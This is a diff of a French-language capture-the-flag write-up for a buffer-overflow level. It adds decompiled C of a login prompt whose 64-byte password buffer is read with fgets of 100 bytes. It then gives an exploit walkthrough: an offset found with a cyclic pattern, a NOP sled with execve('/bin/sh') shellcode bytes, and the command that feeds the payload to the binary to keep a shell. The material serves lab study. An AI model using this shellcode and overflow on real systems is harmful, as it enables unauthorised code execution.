@@ -2,6 +2,57 @@
 
 ## Analyse
 
+```c
+#define USERNAME_MAX 256
+#define PASSWORD_MAX 100
+#define BUFFER_SIZE  64
+
+char a_user_name[USERNAME_MAX];
+
+int verify_user_name(void);
+int verify_user_pass(char *password);
+
+int main(void)
+{
+    char password[BUFFER_SIZE];
+    int user_valid;
+    int pass_valid;
+
+    // Initialize password buffer to zeros
+    memset(password, 0, BUFFER_SIZE);
+
+    puts("********* ADMIN LOGIN PROMPT *********");
+
+    printf("Enter Username: ");
+    fgets(a_user_name, USERNAME_MAX, stdin);
+    user_valid = verify_user_name();
+
+    if (user_valid == 0) {
+        puts("Enter Password: ");
+        fgets(password, PASSWORD_MAX, stdin);
+        pass_valid = verify_user_pass(password);
+
+        // Always prints "nope" regardless of pass_valid value
+        puts("nope, incorrect password...\n");
+        return 1;
+    } else {
+        puts("nope, incorrect username...\n");
+        return 1;
+    }
+}
+
+int verify_user_name(void)
+{
+    printf("verifying username....\n\n");
+    return strncmp(a_user_name, "dat_wil", 7);
+}
+
+int verify_user_pass(char *password)
+{
+    return strncmp(password, "admin", 5);
+}
+```
+
 Buffer `local_54[64]` + `fgets(local_54, 100, ...)` → **débordement de 100 - 64 = 36 bytes minimum**.
 
 ---
@@ -9,16 +60,13 @@ Buffer `local_54[64]` + `fgets(local_54, 100, ...)` → **débordement de 100 - 
 ## Étape 1 : Trouver l'offset avec cyclic pattern
 
 **Cyclic pattern** : chaîne unique où chaque 4-byte chunk est distinct.
+
 ```
 AaA0Aa1Aa2Aa3A...Ae5Ae6Ae7Ae8Ae9Af0...
 ```
 
-**Génération** (200 bytes) :
-```bash
-python -c "import string; p=string.ascii_letters+string.digits; s=''.join([(p[i%len(p)]+p[(i+1)%len(p)]+p[(i+2)%len(p)]+p[(i+3)%len(p)]) for i in range(0,200,4)]); print(s[:200])"
-```
-
 **Finding offset** : Le register qui crash contient une valeur unique → `0x37634136`
+
 ```
 >>> [AaA0Aa1Aa2Aa3A..., trouve 0x37634136 à position 80]
 ```
@@ -37,12 +85,12 @@ python -c "import string; p=string.ascii_letters+string.digits; s=''.join([(p[i%
 shellcode = "\x90" * 40 + "\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80"
 ```
 
-| Partie | But | Détail |
-|--------|-----|--------|
-| `\x90` × 40 | **Nopsled** | Instructions no-op pour accepter imprécision d'adresse |
-| `\x6a\x0b...\xcd\x80` | **Shellcode** | `execve("/bin/sh", NULL, NULL)` (21 bytes) |
-| `"A"` × padding | **Remplissage** | Compléter jusqu'à 80 bytes |
-| `ret_addr` | **Return** | Adresse vers le nopsled (little-endian) |
+| Partie                | But             | Détail                                                 |
+| --------------------- | --------------- | ------------------------------------------------------ |
+| `\x90` × 40           | **Nopsled**     | Instructions no-op pour accepter imprécision d'adresse |
+| `\x6a\x0b...\xcd\x80` | **Shellcode**   | `execve("/bin/sh", NULL, NULL)` (21 bytes)             |
+| `"A"` × padding       | **Remplissage** | Compléter jusqu'à 80 bytes                             |
+| `ret_addr`            | **Return**      | Adresse vers le nopsled (little-endian)                |
 
 ### Calcul
 
@@ -91,8 +139,8 @@ Résultat : lance `/bin/sh`
 (python /tmp/script.py; cat) | env -i PWD=$PWD /home/users/level01/level01
 ```
 
-| Partie | Rôle |
-|--------|------|
-| `python /tmp/script.py` | Génère le payload |
-| `env -i PWD=$PWD` | Lance sans variables d'env |
-| `; cat` | Garde le shell ouvert pour interagir |
+| Partie                  | Rôle                                 |
+| ----------------------- | ------------------------------------ |
+| `python /tmp/script.py` | Génère le payload                    |
+| `env -i PWD=$PWD`       | Lance sans variables d'env           |
+| `; cat`                 | Garde le shell ouvert pour interagir |
